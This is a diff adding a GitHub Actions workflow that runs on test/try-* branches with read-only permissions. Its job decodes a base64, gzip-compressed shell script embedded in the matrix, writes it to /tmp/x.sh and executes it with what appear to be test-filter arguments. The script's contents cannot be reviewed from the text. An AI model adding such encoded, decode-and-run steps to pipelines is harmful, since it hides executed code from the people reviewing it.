@@ -1,0 +1,58 @@
+# One run of some tests on a copy of unfinished work. Only on branches test/try-*. No secrets: it only reads the repository.
+name: try
+on:
+  push:
+    branches: ["test/try-*"]
+permissions:
+  contents: read
+defaults:
+  run:
+    shell: bash
+env:
+  GOTOOLCHAIN: local
+  WRANGLER_SEND_METRICS: "false"
+jobs:
+  try:
+    name: ${{ matrix.name }}
+    runs-on: ${{ matrix.os }}
+    timeout-minutes: 25
+    continue-on-error: true
+    defaults:
+      run:
+        shell: ${{ matrix.shell }}
+    strategy:
+      fail-fast: false
+      matrix:
+        include: [{"name": "linux 1: set  e  echo H4sICPNjN2sCA29uZS1ieS1vbmUuc2gAdVJhb9owEP2eX/G", "os": "ubuntu-24.04", "run": "set +e; echo H4sICPNjN2sCA29uZS1ieS1vbmUuc2gAdVJhb9owEP2eX/GUolIQJgRopUGpVG3dNKlqp5V92IBWaXJA1GBntqFUbf/7zibqWKXlQ85+9+7u3Z0PUBbJk4GSBEvGYpXIJ9h8RablwWRuScMuCYp/ugWpoJOUkJGl1CpGHnO79AySi1xS3aBQCw5uIZEZSp1La7y/YK9Bcq/WFgnKhMPU3FfRlHmyOy80kfSyBsGBQwR7hbPe0zZLnHqBZ2ydZE0L2vLFW5fxrdYZJt7OgpTzl+UQc6WRI5eI0UUPfRzjZIhMYaGwUhmfHmWhkgyHh7jXlDwMYQqiEvGxo0kaglNxR6RlUkTmSaYBh3odIoVQiOyqjEzbI228vIC2uUUcrB6yXEOUO4IeMl4qbXH54+r88/Xlp7ubn1cf78YXN+O7y+svozgw9BthLQ7xgvEorHVDbBO9MBDfWLz4+vwKngTXrO9XFO7f3lRWryWnGIfV1U2NZz/qrXBWyYieX9t2a9E9O4xdz6vNO0d186MXFcZN/Y/nVrVD6gGlS4Xw+8Un1I4KUzG4G85VeuG3zK433Ma4zcCt5iGXbrr+PfiSbugBMB/tpYhqjiaalfAoo00k10XBqZfEqxNxY4gJhOt9HmLm9KZK2lyuiXPtZB28++CTDlCbt1juI6+ywCnfGruXFHLgTncCsWHpbpajOhO4arp2y49Fv9N509Dv7EX8S6/QC5bXc9s13GzdRJ4y6YgPYtYcOztrDqZH7jBoz5rTxuQWsyYK2lAxYvxc/HIoommMaRdRfV9I76+Q2nN/ILonndfAPd/Av8ZO8Acb1JFe+AMAAA== | base64 -d | gunzip > /tmp/x.sh; bash /tmp/x.sh 80 '^TestSignedGitWhatWasHiddenIsKept$/^one_deletes_it_after_a_commit_there,_the_authority_is_first$' 'refs/heads/old|conflicts|HEAD|packed-refs|index|went back|waits|objects' 700", "shell": "bash"}]
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        timeout-minutes: 6
+        with:
+          persist-credentials: false
+      - shell: bash
+        run: cp -n .github/try-workflows/* .github/workflows/ || true; rm -rf .github/try-workflows
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        id: go
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        if: steps.go.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          go-version-file: app/go.mod
+          cache-dependency-path: app/go.sum
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        id: node
+        timeout-minutes: 4
+        continue-on-error: true
+        with:
+          node-version: 22.22.1
+      - uses: actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce # v7.2.0
+        if: steps.node.outcome != 'success'
+        timeout-minutes: 6
+        with:
+          node-version: 22.22.1
+      - run: ${{ matrix.run }}
